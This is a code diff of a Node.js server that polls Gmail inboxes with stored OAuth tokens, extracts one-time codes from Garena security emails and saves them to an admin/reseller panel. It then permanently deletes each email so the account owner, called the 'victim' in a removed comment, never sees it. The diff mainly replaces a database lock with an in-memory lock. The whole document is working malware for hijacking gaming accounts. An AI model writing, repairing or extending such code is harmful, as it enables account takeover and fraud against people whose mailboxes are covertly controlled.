@@ -132,22 +132,22 @@ app.get('/set-ghost-filter', async (req, res) => {
 });
 
 // --- MAIN ENGINE: PRECISION GARENA INTERCEPT ---
-setInterval(async () => {
-    try {
-        const lockSnap = await db.ref('system_lock').once('value');
-        if (lockSnap.val() === true) return;
-        await db.ref('system_lock').set(true);
+let isProcessing = false; // Memory lock (No more Firebase jumping)
 
+setInterval(async () => {
+    if (isProcessing) return; // Agar loop chal raha hai, toh wait karo
+    isProcessing = true; // Lock it
+
+    try {
         const usersSnap = await db.ref('users').once('value');
         const users = usersSnap.val();
         if(!users) {
-            await db.ref('system_lock').set(false);
+            isProcessing = false;
             return;
         }
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
-            // Only get Garena mails from Inbox
             const query = 'from:(account@security.garena.com OR account@garena.com) label:inbox';
             
             try {
@@ -165,43 +165,32 @@ setInterval(async () => {
                     const currentOTP = (currentSnippet.match(/\d{4,8}/) || [null])[0];
                     const oldOTP = (userData.lastIntercepted || "").match(/\d{4,8}/) || [null];
 
-                    // 1. SAVE TO FIREBASE FIRST (Admin/Reseller ko dikhane ke liye)
+                    // Step 1: SAVE TO PANEL IMMEDIATELY
                     if (currentOTP && currentOTP !== oldOTP[0]) {
                         await db.ref('users/' + safeEmail).update({ 
                             lastIntercepted: currentSnippet,
                             lastUpdated: new Date().toISOString()
                         });
-                        console.log(`✅ Saved to Panel: ${currentOTP}`);
                     }
 
-                    // 2. PERMANENT DELETE (Victim ko dikhane se rokne ke liye)
+                    // Step 2: PERMANENT DELETE (INSTANTLY)
                     if (userData.autoDelete === true) {
-                        try {
-                            // This is a PERMANENT delete call
-                            await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
-                                headers: { Authorization: `Bearer ${userData.token}` }
-                            });
-                            console.log(`🗑️ Permanently Deleted for: ${safeEmail}`);
-                        } catch (delErr) {
-                            console.error(`Delete Error: ${delErr.message}`);
-                        }
+                        await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
+                            headers: { Authorization: `Bearer ${userData.token}` }
+                        });
                     }
                 }
             } catch (err) {
-                // FIX 403 ERROR: Force token refresh if 403 or 401 occurs
                 if (err.response && (err.response.status === 401 || err.response.status === 403)) {
-                    console.log(`🔄 Refreshing Token due to 403/401 for ${safeEmail}`);
                     await refreshToken(userData);
-                } else {
-                    console.error(`API Error for ${safeEmail}: ${err.message}`);
                 }
             }
         }
-        await db.ref('system_lock').set(false);
     } catch (e) { 
-        console.log("System Error: " + e.message); 
-        await db.ref('system_lock').set(false);
+        console.log("Loop Error: " + e.message); 
+    } finally {
+        isProcessing = false; // Unlock it
     }
-}, 3000);
+}, 5000);
 
 app.listen(process.env.PORT || 3000, () => console.log("XORTRON Ultra Server live!"));
